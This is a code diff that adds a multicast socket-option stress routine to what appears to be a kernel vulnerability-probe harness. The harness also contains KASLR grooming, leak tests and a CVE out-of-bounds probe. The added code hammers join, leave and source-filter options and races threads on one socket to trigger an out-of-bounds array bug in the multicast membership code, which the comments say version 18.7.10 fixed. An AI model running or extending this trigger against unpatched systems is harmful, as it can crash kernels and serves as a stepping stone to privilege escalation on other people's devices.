@@ -1400,6 +1400,121 @@ static void groom_kaslr_probe(void)
     printf("[i] 43654g: groom leak done\n");
 }
 
+// ===== in_mcast.c 18.7.10 fix probe: ip_moptions membership/filter array OOB =====
+// 18.7.10 added bounds checks in the in_mcast leave/commit paths
+// (imo_membership/imo_mfilters array surgery in inp_leave_group/inm_merge).
+// Hammer every multicast sockopt incl. source filters + join/leave races.
+#include <netinet/in.h>
+#include <arpa/inet.h>
+
+static volatile int g_mcast_stop = 0;
+
+static void mcast_one(int s, int iter)
+{
+    struct ip_mreq mreq;
+    struct ip_mreq_source msrc;
+    struct group_req gr;
+    struct group_source_req gsr;
+    char gbuf[32];
+
+    memset(&mreq, 0, sizeof(mreq));
+    memset(&msrc, 0, sizeof(msrc));
+    memset(&gr, 0, sizeof(gr));
+    memset(&gsr, 0, sizeof(gsr));
+
+    // group addr varies per iter -> forces imo_grow past IP_MIN_MEMBERSHIPS
+    snprintf(gbuf, sizeof(gbuf), "239.1.%d.%d", (iter / 250) & 0xff, iter % 250);
+    inet_pton(AF_INET, gbuf, &mreq.imr_multiaddr.s_addr);
+    mreq.imr_interface.s_addr = htonl(INADDR_ANY);
+
+    msrc.imr_multiaddr = mreq.imr_multiaddr;
+    msrc.imr_sourceaddr.s_addr = htonl(0x0a000001 + (iter % 200));
+    msrc.imr_interface = mreq.imr_interface;
+
+    gr.gr_interface = 0;
+    gr.gr_group.ss_family = AF_INET;
+    ((struct sockaddr_in *)&gr.gr_group)->sin_addr = mreq.imr_multiaddr;
+    ((struct sockaddr_in *)&gr.gr_group)->sin_len = sizeof(struct sockaddr_in);
+
+    gsr.gsr_interface = 0;
+    gsr.gsr_group = gr.gr_group;
+    gsr.gsr_source.ss_family = AF_INET;
+    ((struct sockaddr_in *)&gsr.gsr_source)->sin_addr = msrc.imr_sourceaddr;
+    ((struct sockaddr_in *)&gsr.gsr_source)->sin_len = sizeof(struct sockaddr_in);
+
+    int lvl = IPPROTO_IP;
+    // join variants
+    setsockopt(s, lvl, IP_ADD_MEMBERSHIP, &mreq, sizeof(mreq));
+    setsockopt(s, lvl, MCAST_JOIN_GROUP, &gr, sizeof(gr));
+    setsockopt(s, lvl, IP_ADD_SOURCE_MEMBERSHIP, &msrc, sizeof(msrc));
+    setsockopt(s, lvl, MCAST_JOIN_SOURCE_GROUP, &gsr, sizeof(gsr));
+    // block/unblock source
+    setsockopt(s, lvl, IP_BLOCK_SOURCE, &msrc, sizeof(msrc));
+    setsockopt(s, lvl, MCAST_BLOCK_SOURCE, &gsr, sizeof(gsr));
+    setsockopt(s, lvl, IP_UNBLOCK_SOURCE, &msrc, sizeof(msrc));
+    setsockopt(s, lvl, MCAST_UNBLOCK_SOURCE, &gsr, sizeof(gsr));
+    // bogus leaves (non-member, double leave)
+    struct ip_mreq bogus; memset(&bogus, 0, sizeof(bogus));
+    inet_pton(AF_INET, "239.9.9.9", &bogus.imr_multiaddr.s_addr);
+    bogus.imr_interface.s_addr = htonl(INADDR_ANY);
+    setsockopt(s, lvl, IP_DROP_MEMBERSHIP, &bogus, sizeof(bogus));
+    setsockopt(s, lvl, MCAST_LEAVE_GROUP, &gr, sizeof(gr)); // leave just-joined -> array shift
+    setsockopt(s, lvl, IP_DROP_SOURCE_MEMBERSHIP, &msrc, sizeof(msrc));
+    setsockopt(s, lvl, MCAST_LEAVE_SOURCE_GROUP, &gsr, sizeof(gsr));
+}
+
+static void *mcast_racer(void *arg)
+{
+    int s = *(int *)arg;
+    for (int i = 0; i < 4000 && !g_mcast_stop; i++) {
+        struct ip_mreq mreq;
+        memset(&mreq, 0, sizeof(mreq));
+        char gb[32];
+        snprintf(gb, sizeof(gb), "239.7.%d.%d", (i / 200) & 0xff, i % 200);
+        inet_pton(AF_INET, gb, &mreq.imr_multiaddr.s_addr);
+        mreq.imr_interface.s_addr = htonl(INADDR_ANY);
+        setsockopt(s, IPPROTO_IP, IP_ADD_MEMBERSHIP, &mreq, sizeof(mreq));
+        setsockopt(s, IPPROTO_IP, IP_DROP_MEMBERSHIP, &mreq, sizeof(mreq));
+    }
+    return NULL;
+}
+
+static void mcast_stress(void)
+{
+    printf("[i] 43654x: in_mcast stress start\n");
+    // Phase A: sequential storm on own sockets, forces imo_grow (>20 groups)
+    for (int s_i = 0; s_i < 4; s_i++) {
+        int s = socket(AF_INET, SOCK_DGRAM, 0);
+        if (s < 0) continue;
+        for (int i = 0; i < 300; i++) mcast_one(s, i);
+        close(s);
+    }
+    printf("[i] 43654x: phase A done\n");
+    // Phase B: two threads hammering join/leave on the SAME socket (imo race)
+    int s = socket(AF_INET, SOCK_DGRAM, 0);
+    if (s >= 0) {
+        pthread_t t1, t2;
+        g_mcast_stop = 0;
+        pthread_create(&t1, NULL, mcast_racer, &s);
+        pthread_create(&t2, NULL, mcast_racer, &s);
+        // main thread also joins/leaves to widen race window
+        for (int i = 0; i < 4000 && !g_mcast_stop; i++) {
+            struct ip_mreq mreq; memset(&mreq, 0, sizeof(mreq));
+            char gb[32];
+            snprintf(gb, sizeof(gb), "239.8.%d.%d", (i / 200) & 0xff, i % 200);
+            inet_pton(AF_INET, gb, &mreq.imr_multiaddr.s_addr);
+            mreq.imr_interface.s_addr = htonl(INADDR_ANY);
+            setsockopt(s, IPPROTO_IP, IP_ADD_MEMBERSHIP, &mreq, sizeof(mreq));
+            setsockopt(s, IPPROTO_IP, IP_DROP_MEMBERSHIP, &mreq, sizeof(mreq));
+        }
+        g_mcast_stop = 1;
+        pthread_join(t1, NULL);
+        pthread_join(t2, NULL);
+        close(s);
+    }
+    printf("[i] 43654x: in_mcast stress done\n");
+}
+
 // ===== CVE-2026-43724 DirtySlide: vm_shared_region_slide_page_v5 OOB =====
 // Missing in-page bounds check in the v5 slide walk, reachable via
 // __shared_region_map_and_slide_2_np (syscall 536). Fixed in 18.7.10,
@@ -1567,6 +1682,7 @@ static void ds_probe(void)
         ds_probe();
         cmsg_leak_test();
         groom_kaslr_probe();
+        mcast_stress();
         printf("[i] AVETest: slim sweep finished\n");
     });
 }
